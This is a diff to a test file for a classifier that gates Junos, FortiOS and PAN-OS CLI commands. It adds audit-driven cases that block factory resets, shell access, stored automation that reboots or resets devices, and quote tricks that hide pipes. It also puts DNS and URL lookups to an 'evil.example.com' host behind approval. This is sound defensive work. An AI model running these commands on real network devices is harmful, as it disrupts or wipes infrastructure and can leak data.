@@ -1,5 +1,5 @@
 import { describe, expect, it } from 'vitest'
-import { classify, PLATFORM_LABELS, PLATFORMS, type Platform } from '../src'
+import { classify, classifyConfigLines, PLATFORM_LABELS, PLATFORMS, type Platform } from '../src'
 
 const kind = (cmd: string, p: Platform = 'ios') => classify(cmd, p).kind
 
@@ -294,5 +294,91 @@ describe('unknown pipe hints are actionable', () => {
     expect(r.kind).toBe('blocked')
     expect(r.reason).toMatch(/no read-only output filters/)
     expect(r.reason).not.toMatch(/use ,/)
+  })
+})
+
+// Audit 2026-11-28: each of these bypassed the deny-list or the disruptive confirmation.
+describe('commands carried by a configuration prefix are classified', () => {
+  const config = (cmd: string, p: Platform) => classify(cmd, p, { mode: 'config' })
+  it.each([
+    ['top load factory-default', 'blocked'],
+    ['top save /var/tmp/x', 'blocked'],
+    ['up 1 load override terminal', 'blocked'],
+    ['up load override terminal', 'blocked'],
+    ['top run start shell', 'blocked'],
+    ['top set interfaces ge-0/0/0 disable', 'disruptive'],
+    ['top delete protocols', 'disruptive'],
+    ['top', 'config'],
+    ['up 2', 'config'],
+    ['top set system host-name edge1', 'config'],
+    ['top edit protocols bgp', 'config']
+  ] as const)('junos config: %s → %s', (cmd, expected) => expect(config(cmd, 'junos').kind).toBe(expected))
+
+  it.each([
+    [['config system auto-script', 'edit x', 'set script "execute reboot"', 'end']],
+    [['config global', 'config system auto-script', 'edit x', 'set script "execute reboot"', 'end', 'end']],
+    [['config vdom', 'edit root', 'config system automation-action', 'edit a', 'set script "execute factoryreset"', 'end', 'end']]
+  ])('fortios: blocks stored-CLI automation at every config level %#', (lines) => {
+    expect(classifyConfigLines(lines, 'fortios').some((c) => c.kind === 'blocked')).toBe(true)
+  })
+
+  it('fortios: an ordinary table under config global stays config', () => {
+    expect(classifyConfigLines(['config global', 'config system interface', 'edit port1', 'set alias x', 'next', 'end', 'end'], 'fortios').map((c) => c.kind)).not.toContain('blocked')
+  })
+
+  it.each([
+    "show log messages | match 'x | save /var/tmp/y'",
+    "show log messages | match 'a|tee /var/tmp/z'"
+  ])('junos: a single quote does not hide a pipe: %s', (cmd) => expect(kind(cmd, 'junos')).toBe('blocked'))
+
+  it('junos: documented double-quoted regex pipes stay read', () => {
+    expect(kind('show log messages | match "x | save /var/tmp/y"', 'junos')).toBe('read')
+    expect(kind('show log messages | match "LINK_DOWN|LINK_UP"', 'junos')).toBe('read')
+  })
+})
+
+describe('stored automation and state-changing diagnostics (audit 2026-11-28)', () => {
+  it.each([
+    'set event-options policy p events ui_commit then execute-commands commands "request system reboot"',
+    'set system scripts op file x.slax',
+    'activate event-options policy p'
+  ])('junos config: %s → blocked', (cmd) => expect(classify(cmd, 'junos', { mode: 'config' }).kind).toBe('blocked'))
+  it('junos: deleting stored automation stays an approvable change', () => {
+    expect(classify('delete event-options policy p', 'junos', { mode: 'config' }).kind).toBe('config')
+  })
+  it.each([['diagnose sys ha checksum recalculate', 'config'], ['diag sys ha checksum recalc', 'config'], ['diagnose sys top-summary', 'blocked'], ['diagnose sys ha checksum cluster', 'read']] as const)(
+    'fortios: %s → %s', (cmd, expected) => expect(kind(cmd, 'fortios')).toBe(expected))
+})
+
+describe('PAN-OS lookups that leave the network need approval (audit 2026-11-28)', () => {
+  it.each(['test url secret-data.evil.example.com', 'test dns-proxy dns-signature fqdn secret.evil.example.com'])('%s → config', (cmd) => expect(kind(cmd, 'panos')).toBe('config'))
+  it('local policy tests stay read', () => {
+    expect(kind('test security-policy-match from trust to untrust source 10.0.0.1 destination 192.0.2.1 protocol 6 destination-port 443', 'panos')).toBe('read')
+    expect(kind('test custom-url url www.example.com', 'panos')).toBe('read')
+  })
+})
+
+describe('junos: relative edit paths cannot sidestep the deny-list (audit 2026-11-28)', () => {
+  const kinds = (lines: string[]) => classifyConfigLines(lines, 'junos').map((c) => c.kind)
+  it.each([
+    [['edit event-options', 'set policy p then execute-commands commands "request system reboot"']],
+    [['edit system', 'set scripts op file x.slax']],
+    [['edit system', 'edit scripts']],
+    [['edit system scripts', 'set op file x.slax']]
+  ])('blocks stored automation reached by edit %#', (lines) => expect(kinds(lines)).toContain('blocked'))
+  it.each([[['edit interfaces ge-0/0/0', 'set disable']], [['edit interfaces', 'set ge-0/0/0 disable']], [['edit interfaces', 'set ge-0/0/0 unit 0 disable']]])(
+    'holds a relative disable for confirmation %#', (lines) => expect(kinds(lines)).toContain('disruptive'))
+  it.each([
+    'set groups g event-options policy p then execute-commands commands "request system reboot"',
+    'set groups g system scripts op file x.slax',
+    'activate groups g event-options'
+  ])('blocks stored automation inside configuration groups: %s', (cmd) => expect(classify(cmd, 'junos', { mode: 'config' }).kind).toBe('blocked'))
+  it('holds a disable inside configuration groups for confirmation', () => {
+    expect(classify('set groups g interfaces ge-0/0/0 disable', 'junos', { mode: 'config' }).kind).toBe('disruptive')
+    expect(kinds(['edit groups g event-options', 'set policy p then execute-commands commands "x"'])).toEqual(['blocked', 'blocked'])
+  })
+  it('ordinary relative changes stay config', () => {
+    expect(kinds(['edit system', 'set host-name r1'])).toEqual(['config', 'config'])
+    expect(kinds(['edit protocols bgp', 'set group a type external'])).toEqual(['config', 'config'])
   })
 })
